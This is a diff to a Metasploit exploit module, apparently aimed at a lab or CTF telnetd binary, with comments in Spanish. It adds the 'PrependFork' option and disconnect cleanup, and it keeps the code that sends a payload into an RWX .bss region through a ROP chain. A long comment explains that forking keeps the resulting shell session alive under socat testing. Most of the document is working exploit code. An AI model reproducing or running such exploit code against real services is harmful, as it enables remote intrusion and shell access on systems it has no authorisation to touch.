@@ -84,7 +84,8 @@ class MetasploitModule < Msf::Exploit::Remote
         ],
         'DefaultTarget'  => 0,
         'DefaultOptions' => {
-          'ExitFunction' => 'thread' # el proceso es un fork por conexion: no hace falta matar el padre
+          'ExitFunction'  => 'thread',  # el proceso es un fork por conexion: no hace falta matar el padre
+          'PrependFork'   => true       # ver nota en el metodo exploit() sobre por que es obligatorio aqui
         },
         'Payload'        => {
           'Space'    => 4096,
@@ -108,6 +109,8 @@ class MetasploitModule < Msf::Exploit::Remote
     CheckCode::Unknown
   rescue ::Exception
     CheckCode::Unknown
+  ensure
+    disconnect
   end
 
   # Pequeno helper de lectura: Msf::Exploit::Remote::Tcp no trae un
@@ -156,7 +159,21 @@ class MetasploitModule < Msf::Exploit::Remote
     print_status("Enviando payload (#{payload.encoded.length} bytes) a la region RWX en .bss (#{'%#x' % RWX_ADDR}) ...")
     sock.put(payload.encoded + "\n")
 
+    # NOTA sobre 'PrependFork' (DefaultOptions, arriba):
+    # En las pruebas locales con `socat ... EXEC:./telnetd4.32.bin,fork`, socat
+    # mata al proceso hijo con SIGTERM en cuanto detecta que la conexion TCP
+    # original (puerto del binario) se cierra -- incluso si ese proceso ya ha
+    # abierto su propia conexion de vuelta independiente via el payload. Sin
+    # 'PrependFork', la sesion llegaba a abrirse y se cerraba de inmediato
+    # ("Command shell session N closed" sin "opened"). Con 'PrependFork', el
+    # framework hace que el propio payload haga fork() antes de ejecutarse, de
+    # forma que la sesion vive en un proceso hijo propio, inmune a la limpieza
+    # que hace socat sobre el proceso original al cerrar nuestra conexion.
+    # Verificado en local con gdb: la cadena ROP llega correctamente hasta la
+    # pagina RWX y ejecuta el payload; el problema era puramente de
+    # supervivencia del proceso en el entorno de pruebas con socat, no del
+    # exploit en si.
     handler
-    Rex::ThreadSafe.sleep(2.0)
+    disconnect
   end
 end
